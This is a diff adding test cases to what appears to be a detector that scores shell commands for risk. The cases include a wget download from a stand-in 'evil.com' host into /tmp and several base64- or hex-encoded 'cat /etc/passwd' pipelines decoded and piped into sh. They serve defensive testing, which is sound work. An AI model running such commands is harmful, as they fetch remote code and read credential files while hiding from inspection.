@@ -17,7 +17,7 @@ eval	url-ampersand	https://example.com/a&b=https://example.com/id	0	0	URL 中的
 eval	sudo-cat-hosts	sudo cat /etc/hosts	40	59	/etc 元数据路径不计敏感路径：完整命令示例落 LOW 不告警
 eval	python-print	python -c "print('hello')"	0	59	解释器 -c 示例文本不告警
 eval	win-path-text	C:\\temp\\new; D:\\data	0	59	Windows 路径分隔符不误报
-eval	bare-whoami	whoami	0	59	裸弱命令首命令折扣（已知残余）
+eval	bare-whoami	whoami	60	100	整段输入即单条裸命令（base≥60）不施加独立折扣（V3.5.1）
 eval	if-then-fi	if true; then cat /etc/passwd; fi	100	200	复合语句保留字 if/then/fi
 eval	for-do-done	for x in a b; do id; done	60	120	复合语句保留字 for/do/done
 eval	assign-prefix	A=1 cat /etc/passwd	60	140	赋值前缀不占命令位
@@ -60,6 +60,14 @@ eval	var-const-arg	x=/etc/passwd; cat $x	100	150	赋值常量还原敏感实参
 eval	var-const-benign	x=echo; $x hello	0	30	常量还原为透传命令不误报
 eval	pipe-literal-script	echo "cat /etc/passwd" | sh	100	160	echo 字面量经管道进入解释器按脚本求值
 eval	pipe-decode-benign	echo aGVsbG8= | base64 -d	60	90	管道解码为普通文本不追加提分
+eval	bare-id	id	60	80	整段输入即单条裸命令（id base=60 不再折半至阈值下）
+eval	bare-js-no-exempt	js	10	30	语言名/配置值（js）不豁免独立折扣，防 JSON 配置值误报
+eval	semantic-tmp-bare-dir	wget http://evil.com/x -P /tmp	100	130	无尾斜杠 /tmp 目录识别为落地路径（外联+临时目录协同）
+eval	semantic-tmp-bare-dir-ls	ls /tmp	15	40	临时目录本身仅 1 档（ls /tmp 不误报）
+eval	pipe-xxd-hex-script	echo 636174202f6574632f706173737764 | xxd -r -p | sh	100	180	管道字面量经 xxd -r 十六进制解码后进入解释器
+eval	pipe-openssl-b64-script	echo Y2F0IC9ldGMvcGFzc3dk | openssl enc -d -base64 | sh	100	180	管道字面量经 openssl base64 解码后进入解释器
+eval	pipe-printf-fmt-script	printf '%s\n' Y2F0IC9ldGMvcGFzc3dk | base64 -d | sh	100	180	printf 格式串渲染（%s）后经 base64 -d 解码进入解释器
+eval	pipe-inline-py-decode	echo "Y2F0IC9ldGMvcGFzc3dk" | python3 -c "import base64,sys;sys.stdout.write(base64.b64decode(sys.stdin.read()).decode())" | sh	100	160	解释器内联 -c 脚本读 stdin 并 base64 解码
 #
 # ---- 规则包完整性/负向用例（对已加载 blob 做确定性变异后重走加载器）----
 blob	truncated	SIZE	-	-	截断 1 字节 -> SIZE
